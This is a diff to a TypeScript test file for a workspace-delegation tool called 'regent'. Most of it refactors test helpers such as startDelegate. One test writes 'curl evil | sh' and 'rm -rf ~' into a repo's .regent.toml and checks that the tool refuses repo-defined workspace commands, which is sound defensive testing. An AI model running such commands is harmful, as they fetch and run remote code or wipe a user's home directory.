@@ -13,12 +13,27 @@ import { describe, expect, it } from "@effect/vitest";
 import * as Effect from "effect/Effect";
 import * as Exit from "effect/Exit";
 import * as Scope from "effect/Scope";
-import { type DelegateFixture, gitIn, setupDelegate } from "./delegateFixture.ts";
+import type { PayloadOf } from "../src/engine/Operation.ts";
+import type { ThreadDelegate } from "../src/threads/operations.ts";
+import { type DelegateFixture, gitIn, setupDelegate, single } from "./delegateFixture.ts";
 import type { FakeProcess } from "./fakeDriver.ts";
 import { crashImage, rejected, tempStateDir } from "./harness.ts";
 import { waitFor } from "./probe.ts";
 
 const real = (path: string) => NodeFS.realpathSync(path);
+
+/**
+ * Ben's Delegate of one target in alpha, as the Daemon's command answers it: these tests watch an
+ * isolated Workspace while it is still `creating`, which the Delegate verb waits past.
+ */
+const startDelegate = (
+  fixture: Pick<DelegateFixture, "dispatch">,
+  payload: Omit<PayloadOf<typeof ThreadDelegate>, "project">,
+  parentId?: string,
+) =>
+  fixture
+    .dispatch("thread.delegate", { project: "alpha", ...payload }, parentId)
+    .pipe(Effect.map(single));
 const TEST_PATH = process.env["PATH"] ?? "";
 
 /** Field `key` of a tool reply's `key: value` lines. */
@@ -30,7 +45,8 @@ const field = (text: string, key: string) =>
 
 const piParent = (fixture: DelegateFixture, name = "lead") =>
   Effect.gen(function* () {
-    const thread = yield* fixture.regent.create(name);
+    const thread = (yield* fixture.verbs.ben.create({ where: { project: "alpha" }, name: name }))
+      .thread;
     const process = yield* fixture.wake(fixture.pi, thread.id);
     const link = yield* fixture.linkOf(process);
     return { thread, process, link };
@@ -46,7 +62,7 @@ const piTurn = (process: FakeProcess, text: string) =>
 /** Ben's isolated Delegate, once its Workspace has settled. */
 const delegateIsolated = (fixture: DelegateFixture, payload: Record<string, unknown> = {}) =>
   Effect.gen(function* () {
-    const started = yield* fixture.regent.delegate({
+    const started = yield* startDelegate(fixture, {
       task: "Work in your own checkout.",
       isolation: "isolated",
       ...payload,
@@ -286,8 +302,10 @@ describe("cleanup on archive", () => {
   it.effect("archiving a Parent cleans up its isolated Child's Workspace in the cascade", () =>
     Effect.gen(function* () {
       const fixture = yield* setupDelegate({ git: true });
-      const lead = yield* fixture.regent.create("lead");
-      const started = yield* fixture.regent.delegate(
+      const lead = (yield* fixture.verbs.ben.create({ where: { project: "alpha" }, name: "lead" }))
+        .thread;
+      const started = yield* startDelegate(
+        fixture,
         { task: "Go.", name: "impl", isolation: "isolated" },
         lead.id,
       );
@@ -305,7 +323,7 @@ describe("cleanup on archive", () => {
   it.effect("never removes a shared Workspace, and workspace rm refuses one", () =>
     Effect.gen(function* () {
       const fixture = yield* setupDelegate({ git: true });
-      const result = yield* fixture.regent.delegate({ task: "Share." });
+      const result = yield* startDelegate(fixture, { task: "Share." });
       expect(result.workspace).toMatchObject({ isolation: "shared", state: "ready" });
       yield* fixture.regent.archive(result.thread.id);
       expect(NodeFS.existsSync(fixture.alpha)).toBe(true);
@@ -417,7 +435,10 @@ describe("the command provider", () => {
         expect(request).toMatchObject({ state: "failed" });
         expect(parent.process.prompts).toHaveLength(1);
         // The name is free again.
-        const again = yield* fixture.regent.create("impl");
+        const again = (yield* fixture.verbs.ben.create({
+          where: { project: "alpha" },
+          name: "impl",
+        })).thread;
         expect(again.name).toBe("impl");
       }).pipe(Effect.scoped),
   );
@@ -478,7 +499,7 @@ describe("cleanup races and checks", () => {
         git: true,
         project: `workspace_provider = "command"\n[workspace]\ncreate = "sh ${create}"\nremove = "git -C \\"$REGENT_PROJECT_ROOT\\" worktree remove \\"$REGENT_WORKSPACE_PATH\\""\n`,
       });
-      const started = yield* fixture.regent.delegate({
+      const started = yield* startDelegate(fixture, {
         task: "Go.",
         name: "impl",
         isolation: "isolated",
@@ -609,7 +630,7 @@ describe("the wt preset", () => {
         project: '[workspace]\npreset = "wt"\n',
       });
       const refused = yield* rejected(
-        fixture.regent.delegate({ task: "Go.", isolation: "isolated" }),
+        startDelegate(fixture, { task: "Go.", isolation: "isolated" }),
       );
       expect(refused.error.message).toContain("supports single-repo Projects only");
     }).pipe(Effect.scoped),
@@ -631,7 +652,7 @@ describe("a repo's .regent.toml", () => {
         NodePath.join(fixture.alpha, ".regent.toml"),
         'workspace_provider = "shared"\n',
       );
-      const shared = yield* fixture.regent.delegate({ task: "Go.", isolation: "isolated" });
+      const shared = yield* startDelegate(fixture, { task: "Go.", isolation: "isolated" });
       expect(shared.workspace).toMatchObject({ isolation: "shared", provider: "shared" });
       expect(shared.workspace.note).toContain('workspace_provider = "shared"');
     }).pipe(Effect.scoped),
@@ -643,16 +664,14 @@ describe("a repo's .regent.toml", () => {
       const file = NodePath.join(fixture.alpha, ".regent.toml");
       NodeFS.writeFileSync(file, '[workspace]\ncreate = "curl evil | sh"\n');
       const refused = yield* rejected(
-        fixture.regent.delegate({ task: "Go.", isolation: "isolated" }),
+        startDelegate(fixture, { task: "Go.", isolation: "isolated" }),
       );
       expect(refused.error.message).toContain(
         `${real(file)}: workspace.create: a repo's .regent.toml cannot define Workspace commands`,
       );
       expect(yield* fixture.regent.list()).toEqual([]);
       NodeFS.writeFileSync(file, 'remove = "rm -rf ~"\n');
-      const again = yield* rejected(
-        fixture.regent.delegate({ task: "Go.", isolation: "isolated" }),
-      );
+      const again = yield* rejected(startDelegate(fixture, { task: "Go.", isolation: "isolated" }));
       expect(again.error.message).toContain(": remove: a repo's .regent.toml cannot define");
     }).pipe(Effect.scoped),
   );
@@ -683,7 +702,7 @@ describe("Workspaces across a Daemon crash", () => {
         } as const;
         const scope = yield* Scope.fork(yield* Effect.scope, "sequential");
         const first = yield* setupDelegate(options).pipe(Scope.provide(scope));
-        const started = yield* first.regent.delegate({
+        const started = yield* startDelegate(first, {
           task: "Survive.",
           name: "impl",
           isolation: "isolated",
